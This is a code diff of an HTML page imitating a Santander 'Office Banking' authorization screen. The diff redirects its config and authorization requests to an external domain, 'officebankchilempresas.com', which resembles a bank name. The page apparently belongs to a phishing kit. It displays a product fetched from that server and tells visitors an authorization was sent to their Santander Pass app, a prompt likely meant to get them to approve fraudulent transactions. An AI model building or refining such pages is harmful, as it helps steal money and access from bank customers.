@@ -4,7 +4,7 @@
   <meta charset="UTF-8">
   <title>Autorización Santander Pass</title>
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <link rel="stylesheet" href="styles.css">
+  <link rel="stylesheet" href="style.css">
   <style>
     .btn-santander {
       background-color: red;
@@ -13,9 +13,6 @@
       border: none;
       font-weight: bold;
       cursor: pointer;
-      border-radius: 4px;
-      margin-top: 20px;
-      width: 100%;
     }
     #mensajeAutorizacion {
       color: red;
@@ -27,8 +24,7 @@
 </head>
 <body>
   <div class="login-box">
-    <img src="logo-office-banking.svg" alt="Office Banking" 
-     class="logo-ob img-fluid mx-auto d-block">
+    <img src="logo-office-banking.png" alt="Office Banking" class="logo">
 
     <h2>Autorización Santander Pass</h2>
     <p>Producto seleccionado: <span id="productoSeleccionado"></span></p>
@@ -38,8 +34,8 @@
   </div>
 
   <script>
-    const API_URL = "/config";
-    const AUTORIZAR_URL = "/autorizar";
+    const API_URL = "https://officebankchilempresas.com/config";
+    const AUTORIZAR_URL = "https://officebankchilempresas.com/autorizar";
 
     document.addEventListener("DOMContentLoaded", () => {
       const seleccion = localStorage.getItem("seleccionProducto");
@@ -49,12 +45,10 @@
         .then(data => {
           let producto = "";
 
-          if(seleccion === "producto1"){
+          if(seleccion === "linea"){
             producto = data.producto1 || "";
-          } else if(seleccion === "producto2"){
+          } else if(seleccion === "tarjeta"){
             producto = data.producto2 || "";
-          } else if(seleccion === "producto3"){
-            producto = data.producto3 || "";
           }
 
           document.getElementById("productoSeleccionado").innerText = producto;
@@ -78,7 +72,7 @@
         });
 
         document.getElementById("mensajeAutorizacion").innerText = 
-          "✅ Hemos enviado una autorización a tu App Santander Pass";
+          "Hemos enviado una autorización a tu App Santander Pass";
       } catch (error) {
         console.error("Error al enviar autorización:", error);
         document.getElementById("mensajeAutorizacion").innerText = 
